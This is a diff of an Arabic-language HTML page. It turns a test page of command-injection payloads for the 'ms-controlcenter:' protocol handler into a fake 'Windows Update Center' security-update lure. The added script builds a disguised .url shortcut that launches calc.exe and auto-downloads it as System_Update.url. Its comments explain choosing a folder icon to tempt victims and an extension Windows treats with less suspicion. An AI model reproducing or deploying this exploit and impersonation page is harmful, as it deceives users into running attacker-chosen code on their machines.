@@ -1,28 +1,54 @@
 <!DOCTYPE html>
-<html lang="ar">
+<html lang="ar" dir="rtl">
 <head>
     <meta charset="UTF-8">
-    <title>Final Chain Test</title>
+    <title>Windows Update Center</title>
     <style>
-        body { background: #000; color: #0f0; text-align: center; padding-top: 50px; font-family: monospace; }
-        .btn { padding: 15px; margin: 10px; background: #222; color: #0f0; border: 1px solid #0f0; cursor: pointer; width: 450px; }
+        body { background: #111; color: white; font-family: sans-serif; text-align: center; padding-top: 100px; }
+        .box { border: 1px solid #00ff00; padding: 40px; display: inline-block; border-radius: 10px; box-shadow: 0 0 20px #00ff00; }
+        .loading { color: #00ff00; font-weight: bold; margin-bottom: 20px; }
     </style>
 </head>
 <body>
-    <h1>محاولة كسر سياق الويندوز (Context Break)</h1>
-    
-    <button class="btn" onclick="pwn('test%22%20%7C%20calc.exe%20%22')">1. استخدام الـ Pipe (|)</button><br>
 
-    <button class="btn" onclick="pwn('test%22%20%26%20calc.exe%20%22')">2. استخدام الـ Ampersand (&)</button><br>
+<div class="box">
+    <div class="loading" id="status">جاري فحص توافق النظام...</div>
+    <h2>تحديث أمان ويندوز 2026</h2>
+    <p>يجب تحميل وتشغيل ملف الارتباط لإتمام العملية.</p>
+    <button onclick="generateAndPush()" style="padding: 15px 30px; cursor: pointer;">تحميل التحديث الآن</button>
+</div>
 
-    <button class="btn" onclick="pwn('%22%20%26%20start%20calc.exe%20%26%20%22')">3. استخدام Start Command</button>
+<script>
+    function generateAndPush() {
+        // 1. محتوى ملف الـ .url
+        // إحنا هنستخدم أيقونة الـ Folder عشان نغري المستخدم يفتحها
+        const urlContent = `[{000214A0-0000-0000-C000-000000000046}]
+Prop3=19,2
+[InternetShortcut]
+IDList=
+URL=ms-controlcenter:url=calc.exe
+IconIndex=3
+IconFile=C:\\Windows\\System32\\shell32.dll`;
 
-    <script>
-        function pwn(payload) {
-            const finalUrl = "ms-controlcenter:url=" + payload;
-            console.log("🚀 جاري الإرسال: " + finalUrl);
-            window.location.href = finalUrl;
-        }
-    </script>
+        // 2. تحويل النص إلى "Blob" (ملف في ذاكرة المتصفح)
+        const blob = new Blob([urlContent], { type: 'application/x-msdownload' });
+        const url = window.URL.createObjectURL(blob);
+
+        // 3. إنشاء رابط تحميل وهمي والضغط عليه أوتوماتيكياً
+        const a = document.createElement('a');
+        a.href = url;
+        a.download = 'System_Update.url'; // الويندوز بيتعامل مع الامتداد ده بحساسية أقل
+        document.body.appendChild(a);
+        a.click();
+
+        // تنظيف الميموري
+        window.URL.revokeObjectURL(url);
+        document.getElementById('status').innerText = "تم التحميل! يرجى فتح الملف لإصلاح النظام.";
+    }
+
+    // (اختياري) تشغيل تلقائي بمجرد دخول الصفحة بعد 3 ثواني
+    // window.onload = () => { setTimeout(generateAndPush, 3000); };
+</script>
+
 </body>
 </html>
